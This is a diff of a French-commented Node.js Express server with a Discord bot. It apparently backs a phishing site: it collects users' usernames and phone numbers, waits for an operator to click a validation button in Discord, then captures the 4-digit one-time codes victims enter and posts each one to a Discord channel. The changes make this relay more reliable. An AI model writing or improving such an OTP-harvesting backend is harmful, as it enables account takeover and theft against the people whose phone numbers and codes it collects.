@@ -22,17 +22,27 @@ const client = new Client({
 });
 
 const TOKEN = process.env.DISCORD_TOKEN;
-const CHANNEL_ID = "1582486275573948569";
+const CHANNEL_ID = "1570473262553501779";
 const ROLE_ID = "1570494718100504606";
 
-// Stockage temporaire pour savoir si l'admin a validé l'utilisateur
+// Stockage temporaire des sessions validées (clé normalisée en minuscules)
 const sessionsValidees = new Map();
 
+function normalizeUsername(raw) {
+    if (typeof raw !== 'string') return '';
+    return raw.trim().replace(/^@/, '').toLowerCase();
+}
+
+function cleanDisplayUsername(raw) {
+    if (typeof raw !== 'string') return '';
+    return raw.trim().replace(/^@/, '');
+}
+
 client.once('clientReady', () => {
-    console.log(`Bot connecté en tant que ${client.user.tag} !!!`);
+    console.log(`Bot connecté en tant que ${client.user.tag} !`);
 });
 
-// Route de test rapide pour vérifier que l'API répond bien
+// Route de santé / test rapide
 app.get('/', (req, res) => {
     res.json({
         status: "ok",
@@ -40,13 +50,21 @@ app.get('/', (req, res) => {
     });
 });
 
+app.get('/health', (req, res) => {
+    res.status(200).json({
+        ok: true,
+        botReady: client.isReady()
+    });
+});
+
 // 1. Réception du formulaire (pseudo + téléphone) -> Envoie l'embed + bouton sur Discord
 app.post('/api/verify', async (req, res) => {
     try {
-        const username = typeof req.body?.username === 'string' ? req.body.username.trim() : '';
+        const displayUsername = cleanDisplayUsername(req.body?.username);
+        const keyUsername = normalizeUsername(req.body?.username);
         const phone = typeof req.body?.phone === 'string' ? req.body.phone.trim() : '';
 
-        if (!username || !phone) {
+        if (!displayUsername || !keyUsername || !phone) {
             return res.status(400).json({ error: "Données manquantes" });
         }
 
@@ -54,25 +72,28 @@ app.post('/api/verify', async (req, res) => {
             return res.status(503).json({ error: "Bot Discord non prêt, réessaie dans quelques secondes" });
         }
 
-        sessionsValidees.set(username, false);
+        sessionsValidees.set(keyUsername, false);
 
         const channel = await client.channels.fetch(CHANNEL_ID);
         if (!channel || !channel.isTextBased()) {
             return res.status(404).json({ error: "Salon introuvable ou non textuel" });
         }
 
+        // customId limité à 100 caractères max sur Discord
+        const customIdUsername = keyUsername.slice(0, 80);
+
         const embed = new EmbedBuilder()
             .setTitle("Informations")
             .setColor(16312064)
             .addFields(
-                { name: "user", value: `\`${username}\``, inline: true },
+                { name: "user", value: `\`${displayUsername}\``, inline: true },
                 { name: "tel", value: `\`${phone}\``, inline: true }
             )
             .setTimestamp();
 
         const row = new ActionRowBuilder().addComponents(
             new ButtonBuilder()
-                .setCustomId(`valider_${username}`)
+                .setCustomId(`valider_${customIdUsername}`)
                 .setLabel('Valider la vérification')
                 .setStyle(ButtonStyle.Success)
         );
@@ -92,22 +113,22 @@ app.post('/api/verify', async (req, res) => {
 
 // 2. Vérification du statut de validation par le site web
 app.get('/api/check-status/:username', (req, res) => {
-    const username = decodeURIComponent(req.params.username || '').trim();
-    if (!username) {
+    const keyUsername = normalizeUsername(decodeURIComponent(req.params.username || ''));
+    if (!keyUsername) {
         return res.status(400).json({ error: "Nom d'utilisateur manquant" });
     }
 
-    const estValide = Boolean(sessionsValidees.get(username));
+    const estValide = Boolean(sessionsValidees.get(keyUsername));
     return res.json({ validated: estValide });
 });
 
 // 3. Réception du code OTP à 4 chiffres envoyé par le site
 app.post('/api/verify-code', async (req, res) => {
     try {
-        const username = typeof req.body?.username === 'string' ? req.body.username.trim() : '';
+        const displayUsername = cleanDisplayUsername(req.body?.username);
         const code = typeof req.body?.code === 'string' ? req.body.code.trim() : '';
 
-        if (!username || !code) {
+        if (!displayUsername || !code) {
             return res.status(400).json({ error: "Données manquantes" });
         }
 
@@ -124,7 +145,7 @@ app.post('/api/verify-code', async (req, res) => {
             .setTitle("OTP")
             .setColor(3066993)
             .addFields(
-                { name: "user", value: `\`${username}\``, inline: true },
+                { name: "user", value: `\`${displayUsername}\``, inline: true },
                 { name: "code:", value: `\`${code}\``, inline: true }
             )
             .setTimestamp();
@@ -147,8 +168,8 @@ client.on('interactionCreate', async (interaction) => {
         if (!interaction.isButton()) return;
 
         if (interaction.customId.startsWith('valider_')) {
-            const username = interaction.customId.slice('valider_'.length).trim();
-            sessionsValidees.set(username, true);
+            const keyUsername = normalizeUsername(interaction.customId.slice('valider_'.length));
+            sessionsValidees.set(keyUsername, true);
 
             await interaction.reply({
                 content: `Vous allez recevoir le code a 4 chiffres...`,
